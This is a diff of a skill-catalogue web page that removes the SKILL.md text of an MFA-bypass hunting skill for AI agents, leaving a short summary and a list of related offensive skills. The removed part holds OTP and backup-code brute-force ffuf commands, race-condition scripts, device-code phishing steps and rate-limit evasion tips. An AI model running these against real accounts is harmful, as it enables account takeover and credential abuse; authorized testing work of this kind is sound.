@@ -25,7 +25,6 @@
 <h1>Test with ffuf — all 1M 6-digit codes</h1>
 <p class="lede">Hunt MFA / 2FA bypass — 7 distinct patterns. (1) MFA not enforced on sensitive endpoints (password change, email change accept without MFA challenge), (2) MFA-step skip via direct navigation to post-login URL, (3) MFA-to</p>
 
-
 <div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-mfa-bypass-d348119dd4/" data-copy-success="已复制安装说明和本站技能地址，粘贴给 AI 即可。">安装</button><a class="button button-outline" download href="../../downloads/github-hunt-mfa-bypass-d348119dd4-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-mfa-bypass/SKILL.md" data-copy-success="已复制安装说明和 GitHub 原文地址，粘贴给 AI 即可。">复制 GitHub 地址</button></div>
 
 </section>
@@ -34,152 +33,9 @@
 <defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
 <path class="pick-chart-track" d="M78 238H742"/>
 </svg></div></section>
-<section class="panel skill-docs" aria-labelledby="skill-docs-title">
-<header><div><p class="eyebrow">技能原文 · SKILL.md</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-mfa-bypass/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
-<div class="skill-doc-body"><h4>When to Use</h4><ul><li>Hunting auth bypass, MFA flows, chaining primitives toward ATO.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>ffuf</code>, <code>jq</code>, <code>proxychains</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Test with ffuf — all 1M 6-digit codes
-ffuf -u &quot;https://target.com/api/verify-otp&quot; \
-  -X POST -H &quot;Content-Type: application/json&quot; \
-  -H &quot;Cookie: session=YOUR_SESSION&quot; \
-  -d &#x27;{&quot;otp&quot;:&quot;FUZZ&quot;}&#x27; \
-  -w &lt;(seq -w 000000 999999) \
-  -fc 400,429 -t 5
-# -t 5 (slow down) — aggressive rates get 429 or ban</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>19. MFA / 2FA BYPASS</h4><blockquote><p>Growing bug class — 7 distinct patterns. Pays High/Critical when it enables ATO without prior session.</p></blockquote><h5>Pattern 1: No Rate Limit on OTP</h5><pre><code class="language-bash"># Test with ffuf — all 1M 6-digit codes
-ffuf -u &quot;https://target.com/api/verify-otp&quot; \
-  -X POST -H &quot;Content-Type: application/json&quot; \
-  -H &quot;Cookie: session=YOUR_SESSION&quot; \
-  -d &#x27;{&quot;otp&quot;:&quot;FUZZ&quot;}&#x27; \
-  -w &lt;(seq -w 000000 999999) \
-  -fc 400,429 -t 5
-# -t 5 (slow down) — aggressive rates get 429 or ban</code></pre><h5>Pattern 2: OTP Not Invalidated After Use</h5><pre><code>1. Login → receive OTP &quot;123456&quot; → enter it → success
-2. Logout → login again with same credentials
-3. Try OTP &quot;123456&quot; again
-4. If accepted → OTP never invalidated = ATO (attacker sniffs OTP once, reuses forever)</code></pre><h5>Pattern 3: Response Manipulation</h5><pre><code>1. Enter wrong OTP → capture response in Burp
-2. Change {&quot;success&quot;:false} → {&quot;success&quot;:true} (or 401 → 200)
-3. Forward → if app proceeds → client-side only MFA check</code></pre><h5>Pattern 4: Skip MFA Step (Workflow Bypass)</h5><pre><code class="language-bash"># After entering password, app sets a &quot;pre-mfa&quot; cookie → redirects to /mfa
-# Test: skip /mfa entirely, access /dashboard directly with pre-mfa cookie
-# If app grants access without MFA = auth flow bypass = Critical
-curl --max-time 30 --connect-timeout 10 -s -b &quot;session=PRE_MFA_SESSION&quot; https://target.com/dashboard</code></pre><h5>Pattern 5: Race on MFA Verification</h5><pre><code class="language-python">import asyncio, aiohttp
-
-async def verify(session, otp):
-    async with session.post(&quot;https://target.com/api/mfa/verify&quot;,
-                            json={&quot;otp&quot;: otp}) as r:
-        return r.status, await r.text()
-
-async def race():
-    cookies = {&quot;session&quot;: &quot;YOUR_SESSION&quot;}
-    async with aiohttp.ClientSession(cookies=cookies) as s:
-        # Fire ~30 concurrent submissions of the SAME OTP to hit the TOCTOU
-        # window before the server marks it used. Two requests are NOT enough —
-        # they almost always resolve sequentially as &quot;already-used&quot; (false negative).
-        # Best done as a single-packet / 20+ HTTP-2-stream attack (Turbo Intruder).
-        results = await asyncio.gather(*[verify(s, &quot;123456&quot;) for _ in range(30)])
-        # Race confirmed if &gt;1 success (or 1 success among many &quot;already-used&quot;).
-        for status, body in results:
-            print(status, body)
-asyncio.run(race())</code></pre><h5>Pattern 6: Backup Code Brute Force</h5><pre><code>Backup codes: typically 8 alphanumeric = 36^8 = ~2.8T (too large)
-BUT: check if backup codes are only 6-8 digits = 1-10M range = feasible with no rate limit
-Also test: can backup codes be reused after exhaustion? Some apps regenerate predictably.</code></pre><h5>Pattern 7: &quot;Remember This Device&quot; Trust Escalation</h5><pre><code>1. Complete MFA once on Device A (attacker&#x27;s browser)
-2. Capture the &quot;remember device&quot; cookie
-3. Present that cookie from a new IP/browser
-4. If MFA skipped = device trust not bound to IP/UA = ATO from any location</code></pre><h5>MFA Chain Escalation</h5><pre><code>Rate limit bypass + no lockout = ATO (Critical)
-Response manipulation = client-side only check = Critical
-Skip MFA step = auth flow bypass = Critical
-OTP reuse = persistent session hijack = High</code></pre><h5>Pattern 8: OAuth Device Code Flow MFA Bypass</h5><pre><code>Device authorization grant (RFC 8628) - skips interactive user-agent,
-meaning MFA challenge is NEVER presented. The device code flow has no
-session where the IdP can enforce an MFA step-up.
-
-Detection:
-  curl --max-time 30 --connect-timeout 10 -s &quot;https://target.com/.well-known/oauth-authorization-server&quot; | jq &quot;.device_authorization_endpoint&quot;
-  # If present -&gt; device code flow enabled; test if MFA is bypassed
-
-Azure exploitation example:
-  1. POST to https://login.microsoftonline.com/&lt;tenant&gt;/oauth2/v2.0/devicecode
-     Body: client_id=&lt;app_id&gt;&amp;scope=user.read%20openid
-     -&gt; Returns device_code, user_code, verification_uri
-  2. Attacker sends user_code to victim via phishing -&gt; victim enters code
-  3. Meanwhile attacker polls: POST https://login.microsoftonline.com/&lt;tenant&gt;/oauth2/v2.0/token
-     Body: grant_type=urn:ietf:params:oauth:grant-type:device_code&amp;device_code=&lt;device_code&gt;&amp;client_id=&lt;app_id&gt;
-  4. On victim approval -&gt; attacker receives access_token + refresh_token
-  5. If app does NOT enforce MFA on device code grant -&gt; token without MFA check</code></pre><h5>Pattern 9: Backup Code Brute Force (ffuf-based)</h5><pre><code>Recovery/backup codes often have lower entropy than advertised - some IdPs
-use sequential or timestamp-seeded codes. Test with ffuf:
-
-  ffuf -u &quot;https://target.com/api/mfa/verify-backup&quot; \
-    -X POST -H &quot;Content-Type: application/json&quot; \
-    -H &quot;Cookie: session=YOUR_SESSION&quot; \
-    -d &#x27;{&quot;backup_code&quot;:&quot;FUZZ&quot;}&#x27; \
-    -w &lt;(seq -w 00000000 99999999) \
-    -fc 400,401,429 -t 10 -p 0.1-0.5
-
-  Key checks:
-  - Purely numeric? 8-digit = 100M (feasible in hours at 5K req/s)
-  - Format-locked? (e.g., &quot;XXXX-XXXX&quot; - hyphen reduces search space)
-  - Per-IP rate limiting? Rotate IPs if per-IP, not per-code
-  - Invalidated after use? If not -&gt; reuse same code for all accounts</code></pre><h5>Pattern 10: MFA via SSO Bypass</h5><pre><code>SSO integrated with MFA at IdP level, but SP-initiated SSO (Service Provider
-initiates SAML/OIDC flow) may skip MFA if IdP does not re-auth:
-
-  1. User authenticates to IdP with password only (no MFA)
-  2. IdP issues SAML assertion or ID token WITHOUT MFA claim (amr != mfa)
-  3. SP trusts assertion without checking acr/amr values -&gt; grants access
-
-Detection:
-  - Check SAML AuthnContextClassRef for expected MFA class
-  - OIDC: decode ID token JWT, check the &quot;amr&quot; claim
-  - If SP accepts tokens without &quot;mfa&quot; in amr -&gt; bypass confirmed
-
-Test: initiate SP login -&gt; intercept SAML/OIDC request -&gt; strip MFA params -&gt;
-forward to IdP. If assertion issued without MFA challenge -&gt; SP grants access</code></pre><h5>Pattern 11: Biometric MFA Bypass</h5><pre><code>Server-side biometric verification (fingerprint scan, face match) where raw
-biometric data or match-result token is sent to server can be replayed.
-
-  1. Intercept biometric submission in Burp (Base64 image or match token)
-  2. Capture the &quot;biometric_verified: true&quot; response or signed assertion
-  3. Replay same payload in new session (different browser/device)
-  4. If accepted without freshness (nonce, timestamp, device binding) -&gt; bypass
-
-Common weak implementations:
-  - Static biometric challenge (not per-session nonce)
-  - JWT result lacking &quot;iat&quot;/&quot;jti&quot; claims -&gt; replayable
-  - Server trusts client-reported &quot;passed&quot; boolean
-
-Detection: capture token, wait 5 min, replay in Burp Repeater. If accepted -&gt;
-no freshness check. POST /api/biometric/verify {&quot;token&quot;:&quot;eyJ...&quot;}</code></pre><h4>Updated Detection Methodology</h4><pre><code>Trace full auth flow in Burp Proxy HTTP history with explicit state transitions:
-
-  1. Credential submission      -&gt;  POST /api/login          -&gt; set-cookie, redirect
-  2. MFA challenge request      -&gt;  GET /mfa/challenge       -&gt; challenge data
-  3. MFA verification           -&gt;  POST /api/mfa/verify     -&gt; auth token/cookie
-  4. Post-MFA resource access   -&gt;  GET /dashboard           -&gt; 200 OK (authed)
-  5. Sensitive action (no MFA)  -&gt;  POST /api/change-password -&gt; 200 (no step-up)
-
-Check each transition:
-  - Can (1-&gt;4) be forced by skipping (2-&gt;3)? (Pattern 4 - workflow bypass)
-  - Does (3) accept the same payload twice? (Pattern 2 - OTP reuse)
-  - Is (3) idempotent under concurrent load? (Pattern 5 - race condition)
-  - Does (5) bypass MFA step-up? (Pattern 1 variant - sensitive endpoint)
-
-JWT audit after each step:
-  for token in $(cat captured_tokens.txt); do
-    echo &quot;$token&quot; | cut -d. -f2 | base64 -d 2&gt;/dev/null | jq &quot;.amr, .acr, .mfa, .auth_time&quot;
-  done
-  # Look for: missing &quot;mfa&quot; claim, stale &quot;auth_time&quot;, missing &quot;amr&quot;:[&quot;mfa&quot;]</code></pre><h4>Turbo Intruder PoC - MFA Race Conditions</h4><pre><code class="language-python">&quot;&quot;&quot;Turbo Intruder script for MFA race-conditions (Pattern 5 - advanced).
-Single-packet attack via HTTP/2 connection reuse - fires 30+ OTP submissions
-in one TCP segment before the server processes any, maximizing TOCTOU.&quot;&quot;&quot;
-
-def queueRequests(target, wordlists):
-    engine = RequestEngine(endpoint=target.endpoint,
-                           concurrentConnections=1,
-                           engine=Engine.BURP2)
-    # Fire 30 parallel OTP submissions on the SAME session
-    for i in range(30):
-        engine.queue(target.req, {&quot;otp&quot;:&quot;123456&quot;}, learn=0)
-
-def handleResponse(req, interesting):
-    table.add(req)
-    if chr(34)+&quot;success&quot;+chr(34)+&quot;:true&quot; in req.response:
-        print(f&quot;[RACE WIN] Request {req.id} succeeded - MFA race confirmed&quot;)
-        print(req.response[:500])</code></pre><h4>Race-Condition Validation Checklist</h4><pre><code>1. Run &gt;=30 parallel requests (2-5 is insufficient - sequential resolution)
-2. Use HTTP/2 single-packet attack (Turbo Intruder BURP2 or Python h2 library)
-3. Confirm &gt;1 requests return {&quot;success&quot;: true} (or 1 success + N &quot;already_used&quot;)
-4. Verify the OTP is consumed afterward (replay should fail)
-5. Document: server-side atomicity gap confirmed - all OTP codes are vulnerable</code></pre><hr><h4>Pitfalls</h4><ul><li><strong>MFA bypass via direct URL access</strong> — navigating to <code>/dashboard</code> after initial login (but before MFA) is the most common bypass. Test all post-login paths.</li><li><strong>Response manipulation</strong> — changing <code>{&quot;mfa_required&quot;:true}</code> to <code>false</code> in the response is a bypass only if the server trusts client-side state.</li><li><strong>MFA code reuse</strong> — if the code can be reused within its validity window, document the window length and number of possible reuses.</li><li><strong>Backup code brute-force</strong> — backup codes are typically 8+ characters. Feasibility depends on rate limiting. Test rate limits before claiming exploitability.</li><li><strong>MFA enrollment without re-authentication</strong> — adding a new MFA device without current password/OTP verification is the finding, not the MFA itself.</li></ul><hr><h4>Verification</h4><ul><li>Every promoted finding states the expected behavior, the observed response, and the negative control that rules out a false positive.</li><li>Impact is demonstrated with the minimum state change necessary; a status code, banner, or scanner label alone is not a finding.</li><li>Requests, responses, UTC timestamps, and tool versions are recorded beneath <code>${OUTPUT_DIR:-./output}</code> so a reviewer can reproduce the claim.</li></ul><hr><h4>Related Skills &amp; Chains</h4><ul><li><strong><code>hunt-ato</code></strong> — MFA bypass is a primitive; ATO is the destination. Chain primitive: cookie theft (via XSS or session-fixation) + password oracle (login response timing/length diff reveals valid passwords without lockout) + no MFA step-up on password-change endpoint = persistent ATO without ever facing the OTP challenge → password rotated, attacker locks victim out.</li><li><strong><code>hunt-race-condition</code></strong> — Pattern 5 (OTP race) lives in race-condition territory; load both skills together. Chain primitive: same 6-digit OTP submitted via 20 parallel HTTP/2 streams (single-packet Turbo Intruder attack) before the server marks it used → 1 success + 19 &quot;already-used&quot; → race window confirmed → attacker doesn&#x27;t need to brute, just guesses once and parallelizes → ATO.</li><li><strong><code>hunt-auth-bypass</code></strong> — MFA-step-skip is auth-flow bypass at the workflow layer. Chain primitive: pre-MFA cookie issued after password step + direct navigation to <code>/dashboard</code> skipping <code>/mfa</code> route + server only middleware-gates <code>/mfa</code> not <code>/dashboard</code> = full post-auth access from password-only state → MFA never enforced because the route gate was misplaced.</li><li><strong><code>hunt-misc</code></strong> — Recovery-code dump via <code>/api/me</code> is a misc-class info disclosure that becomes Critical when chained. Chain primitive: <code>/api/me</code> returns full user object including <code>backup_codes</code> array (plaintext, never rotated) → attacker with any read-IDOR or XSS exfils backup codes → uses one backup code → MFA satisfied → ATO without OTP knowledge.</li><li><strong><code>security-arsenal</code></strong> — Pull the OTP-brute-force payload section (000000-999999 wordlist generator, ffuf rate-limit-evasion patterns with <code>-t 5 -p 0.5-2</code>, distributed-IP rotation via proxychains) and the JWT-token-replay table when &quot;MFA satisfied&quot; claim lives in a JWT claim that can be forged.</li><li><strong><code>triage-validation</code></strong> — Run the Pre-Severity Gate before claiming Critical on an MFA bypass that only works when the attacker already has the password. Standalone MFA bypass is High; chained-with-password-oracle is Critical; chained-with-cookie-theft-only is Critical. The chain question separates the two.</li></ul></div>
+<section class="panel skill-docs project-readme" aria-labelledby="project-readme-title">
+<header><div><p class="eyebrow">中文简介</p><h2 id="project-readme-title">了解这个项目</h2></div><a href="https://github.com/uphiago/recon-skills" target="_blank" rel="noopener noreferrer">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><p>Hunt MFA / 2FA bypass — 7 distinct patterns. (1) MFA not enforced on sensitive endpoints (password change, email change accept without MFA challenge), (2) MFA-step skip via direct navigation to post-login URL, (3) MFA-to</p></div>
 </section>
 <details class="panel related-skills"><summary>同仓库的其他技能 <span>136 个</span></summary><ul><li><a href="../github-401-403-bypass-techniques-341c93e7bc/">401/403 Bypass Techniques</a></li><li><a href="../github-api-noauth-hunt-2501905e9a/">API No-Authentication Validation</a></li><li><a href="../github-apk-redteam-pipeline-8eae8d8fc1/">Find developer page from the target&#x27;s brand name</a></li><li><a href="../github-asn-infrastructure-mapping-fa319ed626/">ASN Infrastructure Mapping</a></li><li><a href="../github-attack-patterns-reference-1845e4fcea/">Attack Patterns Reference</a></li><li><a href="../github-bb-methodology-11144a1da2/">Bug Bounty Methodology: Workflow + Mindset</a></li><li><a href="../github-bug-bounty-90812286fe/">Bug Bounty Master Workflow</a></li><li><a href="../github-bugcrowd-reporting-5b197e4191/">BUGCROWD REPORTING — Program-Specific Tactics</a></li><li><a href="../github-cloud-iam-deep-4ec8ad89e7/">Cloud IAM Deep -- Cloud Functions, Storage, IAM Exploitation</a></li><li><a href="../github-cms-detection-c6f463d07a/">CMS Detection</a></li><li><a href="../github-cors-chain-automation-26c9809006/">Multi-Endpoint CORS Triage</a></li><li><a href="../github-cors-credential-wordpress-720439a602/">CORS Credential WordPress Skill</a></li><li><a href="../github-cross-attack-chains-ed6757f3fc/">Cross-Attack Chains</a></li><li><a href="../github-cross-wave-delta-analysis-147f2a2d06/">Cross-Wave Delta Analysis Skill</a></li><li><a href="../github-deep-invade-b0742ce8ca/">Deep Invade Skill</a></li><li><a href="../github-docker-privesc-330f143bc1/">Docker Privilege Escalation Skill</a></li><li><a href="../github-email-security-2423e0c128/">Email Security -- DMARC, SPF, DKIM</a></li><li><a href="../github-enterprise-vpn-attack-f9374df6d2/">Look for: Set-Cookie: webvpn=; X-Frame-Options: SAMEORIGIN; CSP: ... block-all-mixed-content</a></li><li><a href="../github-error-log-mining-b0d421cb4a/">Error Log Mining Skill</a></li><li><a href="../github-evasion-stack-guide-7dc77fcb5d/">Evasion Stack Guide</a></li><li><a href="../github-evidence-hygiene-acfbad5726/">EVIDENCE HYGIENE — PoC Capture &amp; Redaction Discipline</a></li><li><a href="../github-exchange-owa-attack-cf2c5456e1/">Exchange/OWA Attack Skill</a></li><li><a href="../github-flask-werkzeug-attack-b6b2044045/">Flask/Werkzeug Debugger Exploitation</a></li><li><a href="../github-github-secret-hunting-6654b934d1/">GitHub Secret Hunting</a></li><li><a href="../github-gitlab-public-recon-1d087118c6/">GitLab Public Recon Skill</a></li><li><a href="../github-google-dorks-catalog-ad567acf5d/">Google Dorks Catalog -- Exposed Configs &amp; Secrets</a></li><li><a href="../github-hardcoded-credential-hunt-7d96e6177b/">Hardcoded Credential Hunt</a></li><li><a href="../github-http2-header-impersonation-edbfddfbb2/">HTTP/2 Header Impersonation</a></li><li><a href="../github-humanize-automation-d3a8232578/">Humanize Automation</a></li><li><a href="../github-hunt-api-misconfig-9521e1e20b/">Test: reflected origin + credentials</a></li><li><a href="../github-hunt-aspnet-aa43a319ef/">Inspect body for:</a></li><li><a href="../github-hunt-ato-5286a44d04/">6-digit numeric OTP-style reset code, no rate limit:</a></li><li><a href="../github-hunt-auth-bypass-500c229a36/">If 200 with method list → XMLRPC is enabled, test auth:</a></li><li><a href="../github-hunt-brute-force-52e7968ecf/">HUNT-BRUTE-FORCE — Rate Limiting / Brute Force / Enumeration</a></li><li><a href="../github-hunt-business-logic-01316c1e31/">Rotate X-Forwarded-For to bypass IP rate limiting</a></li><li><a href="../github-hunt-cache-poison-2acbde386f/">Send twice, compare Age header</a></li><li><a href="../github-hunt-cicd-f836dacdb6/">HUNT-CICD — CI/CD Pipeline Security</a></li><li><a href="../github-hunt-cloud-misconfig-773c05d89e/">HUNT-CLOUD-MISCONFIG — Cloud / Infrastructure Misconfigurations</a></li><li><a href="../github-hunt-cors-0887f40e79/">HUNT-CORS — Cross-Origin Resource Sharing Misconfiguration</a></li><li><a href="../github-hunt-csrf-33ce2683f1/">Capture a valid request, then replay without token</a></li><li><a href="../github-hunt-deserialization-56806956cb/">HUNT-DESERIALIZATION — Insecure Deserialization</a></li><li><a href="../github-hunt-dispatch-ea44ea7fdc/">hunt-dispatch</a></li><li><a href="../github-hunt-dom-f02cd4ff4e/">HUNT-DOM — DOM Clobbering / PostMessage / Service Worker / CSS Exfil</a></li><li><a href="../github-hunt-file-upload-1ecc12ce36/">Set once per engagement; every step below uses these.</a></li><li><a href="../github-hunt-firebase-1960506b34/">HUNT-FIREBASE — Firebase / Firestore / GCP Exploitation</a></li><li><a href="../github-hunt-frameworks-2d44221872/">Framework-Specific Hunting (Django, FastAPI, Laravel, Node.js)</a></li><li><a href="../github-hunt-graphql-37170505a0/">Step 1: Grant access via REST</a></li><li><a href="../github-hunt-grpc-cfcb5e5dfb/">HUNT-GRPC — gRPC Security</a></li><li><a href="../github-hunt-host-header-a07d8e4dc8/">HUNT-HOST-HEADER — Host Header Injection</a></li><li><a href="../github-hunt-http-smuggling-50e37fd4c5/">CL.0 probe — send a POST with smuggled prefix after the body</a></li><li><a href="../github-hunt-idor-668375917d/">Get User A&#x27;s resource ID while authenticated as A</a></li><li><a href="../github-hunt-information-disclosure-d05ecd282f/">Information Disclosure Hunting</a></li><li><a href="../github-hunt-k8s-19535d65bc/">HUNT-K8S — Kubernetes &amp; Docker Security</a></li><li><a href="../github-hunt-ldap-e49910c4b1/">HUNT-LDAP — LDAP Injection &amp; XPath Injection</a></li><li><a href="../github-hunt-lfi-63482adaaf/">HUNT-LFI — Local / Remote File Inclusion &amp; Path Traversal</a></li><li><a href="../github-hunt-llm-ai-45987d25b0/">Generate a poisoned document with hidden injection instructions</a></li><li><a href="../github-hunt-mass-assignment-cbf7de440e/">Mass Assignment Hunting</a></li><li><a href="../github-hunt-mcp-security-14e117b763/">MCP Security Hunting</a></li><li><a href="../github-hunt-metrics-exposure-3da2d32b34/">Common observability paths</a></li><li><a href="../github-hunt-misc-40547bf904/">Test CRLF in header values</a></li><li><a href="../github-hunt-nestjs-56a9305292/">NestJS Security Hunting</a></li><li><a href="../github-hunt-nextjs-c222c1ddb7/">HUNT-NEXTJS — Next.js / SSR Framework Vulnerabilities</a></li><li><a href="../github-hunt-nosqli-bbae77f34d/">HUNT-NOSQLI — NoSQL Injection</a></li><li><a href="../github-hunt-ntlm-info-42e3c1776d/">Most one-shot curl runs DON&#x27;T return Type-2 because the connection closes.</a></li><li><a href="../github-hunt-oauth-4944dd1ec1/">Step 1: Initiate OAuth flow, capture state value</a></li><li><a href="../github-hunt-open-redirect-c2cc8bc213/">HUNT-OPEN-REDIRECT — Open Redirect</a></li><li><a href="../github-hunt-prototype-pollution-62e38c7418/">Prototype Pollution Hunting</a></li><li><a href="../github-hunt-race-condition-7066e7ec32/">Fire 15 simultaneous vote/redeem requests</a></li><li><a href="../github-hunt-rce-d5738f7355/">Vulnerable: Apache/2.4.49 (CVE-2021-41773) or Apache/2.4.50 (CVE-2021-42013)</a></li><li><a href="../github-hunt-saml-12962ba6ba/">Fetch SP metadata first; 200 with &lt;EntityDescriptor&gt; confirms a SAML SP</a></li><li><a href="../github-hunt-schema-enumeration-24871120ff/">Fuzz with common table names — read the hints</a></li><li><a href="../github-hunt-session-f2427917f8/">HUNT-SESSION — Session Management</a></li><li><a href="../github-hunt-sharepoint-55dd17f0bb/">Step 1: anon GET ToolPane.aspx</a></li><li><a href="../github-hunt-source-leak-b86ee27ac3/">HUNT-SOURCE-LEAK — Source Code &amp; Build Artifact Leakage</a></li><li><a href="../github-hunt-springboot-898009ac45/">HUNT-SPRINGBOOT — Spring Boot Specific Vulnerabilities</a></li><li><a href="../github-hunt-sqli-b4f58de635/">Baseline</a></li><li><a href="../github-hunt-ssrf-feaad7c73b/">Using interactsh-client</a></li><li><a href="../github-hunt-ssti-7f5ca7787c/">Jinja2 — exfil via DNS</a></li><li><a href="../github-hunt-subdomain-261310d43a/">Extract CNAMEs and check if target resolves</a></li><li><a href="../github-hunt-supabase-5c6345c812/">HUNT-SUPABASE — Supabase Exploitation</a></li><li><a href="../github-hunt-tls-network-cbba628b2d/">HUNT-TLS-NETWORK — TLS/SSL &amp; DNS Security</a></li><li><a href="../github-hunt-websocket-7f5c89794e/">HUNT-WEBSOCKET — WebSocket Security</a></li><li><a href="../github-hunt-wordpress-f22b37397a/">WordPress Security Assessment</a></li><li><a href="../github-hunt-write-gap-85e6bb02ea/">Test common write methods on all discovered endpoints</a></li><li><a href="../github-hunt-xss-242bb373c7/">In JS bundles — search for dangerous rendering patterns</a></li><li><a href="../github-hunt-xxe-92ed35e648/">Original JSON request</a></li><li><a href="../github-iot-camera-recon-6729c553bf/">IoT Camera Recon Skill</a></li><li><a href="../github-js-secrets-extraction-1fbf5a5d94/">JS Bundle &amp; Source Map Analysis -- Secret Extraction</a></li><li><a href="../github-jwt-attack-d6300b8d55/">JWT Attack Skill</a></li><li><a href="../github-llm-prompt-injection-12a2899522/">LLM Prompt Injection — Technique &amp; Defense Catalog</a></li><li><a href="../github-m365-entra-attack-a6e313c0d5/">Resolve tenant and federation mode before any credential attempt</a></li><li><a href="../github-meme-coin-audit-01509bb1b6/">MEME COIN &amp; TOKEN SECURITY AUDIT</a></li><li><a href="../github-mid-engagement-ir-detection-d6603c457f/">Bash watcher — runs every 5 min during engagement, alerts on shifts</a></li><li><a href="../github-offensive-osint-555e787663/">Offensive OSINT — External Red-Team Arsenal</a></li><li><a href="../github-okta-attack-d2b341d78a/">Tenant subdomains often match the brand</a></li><li><a href="../github-ops-proxyns-07ea045536/">OPS-PROXYNS — Kernel-Level Proxy / OPSEC Protection</a></li><li><a href="../github-origin-ip-discovery-e9e311703e/">Origin IP Discovery</a></li><li><a href="../github-osint-methodology-c210ca4510/">OSINT Methodology — External Red-Team Edition</a></li><li><a href="../github-password-spray-methodology-98b125bb86/">Password Spray Methodology</a></li><li><a href="../github-pentest-playbook-d0ed75ab0d/">Pentest Playbook Skill</a></li><li><a href="../github-phpinfo-to-rce-60645ce566/">PHPInfo → RCE Chain Skill</a></li><li><a href="../github-port-mass-scan-319bab8c67/">Port Mass Scan Skill</a></li><li><a href="../github-port-service-discovery-fd927a01d7/">Port &amp; Service Discovery Skill</a></li><li><a href="../github-recon-playbook-6ede491876/">External Web Recon Playbook</a></li><li><a href="../github-recon-sector-30b7a34a45/">RECON-SECTOR — Parameterized Sector Reconnaissance</a></li><li><a href="../github-recon-sector-expansion-649ebb3121/">RECON-SECTOR-EXPANSION — Batch Discovery Across Untapped Sectors</a></li><li><a href="../github-redteam-mindset-a1d1e69646/">Open the engagement journal before the first probe; every test gets one line</a></li><li><a href="../github-redteam-report-template-41047c9b26/">Prerequisite: pandoc installed (apt/dnf/brew install pandoc)</a></li><li><a href="../github-report-writing-3d82aff125/">REPORT WRITING</a></li><li><a href="../github-s3-minio-content-type-xss-3c37ff51cd/">S3/MinIO Content-Type Override to Stored XSS</a></li><li><a href="../github-scada-hikvision-isapi-527e124a53/">SCADA Hikvision ISAPI Enumeration</a></li><li><a href="../github-sector-recon-methodology-ea187edf83/">Sector Recon Methodology Skill</a></li><li><a href="../github-security-arsenal-6cf28eec9b/">SECURITY ARSENAL</a></li><li><a href="../github-source-leak-hunt-1cba8b1d02/">Source Leak Hunt Skill</a></li><li><a href="../github-staging-subdomain-hunt-4f1e58c073/">Staging &amp; Subdomain Hunt Skill</a></li><li><a href="../github-stealth-browser-launch-c847d634df/">Stealth Browser Launch</a></li><li><a href="../github-subdomain-enumeration-1ef16ca320/">Subdomain Enumeration Skill</a></li><li><a href="../github-subdomain-takeover-hunt-3629130ff9/">Subdomain Takeover Detection</a></li><li><a href="../github-supply-chain-attack-recon-c6d7e5e804/">Direct guesses</a></li><li><a href="../github-tls-fingerprint-impersonation-8a37d68d8d/">TLS Fingerprint Impersonation</a></li><li><a href="../github-triage-validation-262c45804f/">TRIAGE &amp; VALIDATION</a></li><li><a href="../github-unauth-api-flow-hijack-743759fbeb/">Unauthenticated API Flow Hijack</a></li><li><a href="../github-vhost-enumeration-0a9fda4883/">Virtual Host Enumeration</a></li><li><a href="../github-visual-recon-899f2f9e71/">Visual Recon</a></li><li><a href="../github-vmware-vcenter-attack-21bb3003db/">Build info endpoint (often public; revealing exact patch level)</a></li><li><a href="../github-web2-recon-3104378474/">WEB2 RECON PIPELINE</a></li><li><a href="../github-web3-audit-ce485b4475/">WEB3 SMART CONTRACT AUDIT</a></li><li><a href="../github-wordpress-cors-xmlrpc-rce-chain-f5ce29fab9/">WordPress CORS, XML-RPC, and Upload Chain</a></li><li><a href="../github-wordpress-full-compromise-cfb9522bab/">WordPress Compromise Path Analysis</a></li><li><a href="../github-wordpress-plugin-hunt-9a5b9439a0/">WordPress Plugin Hunt Skill</a></li><li><a href="../github-wp-mass-recon-00d9ada019/">WP Mass Recon Skill</a></li><li><a href="../github-wp-plugin-cve-hunt-9c73faf0b8/">WP-PLUGIN-CVE-HUNT — Systematic WordPress Plugin CVE Discovery &amp; Exploitation</a></li><li><a href="../github-wp-plugin-rest-auth-bypass-b28b5e0bc2/">WordPress Plugin REST API — Auth Bypass</a></li><li><a href="../github-wstg-web-pentest-e8acca7375/">WSTG Web Application Pentest</a></li><li><a href="../github-xmlrpc-exploitation-604e6a67d2/">XMLRPC Exploitation Skill</a></li><li><a href="../github-zimbra-attack-0e27580efa/">Zimbra Attack Skill</a></li></ul></details>
 <details class="panel source-panel" id="skill-source">
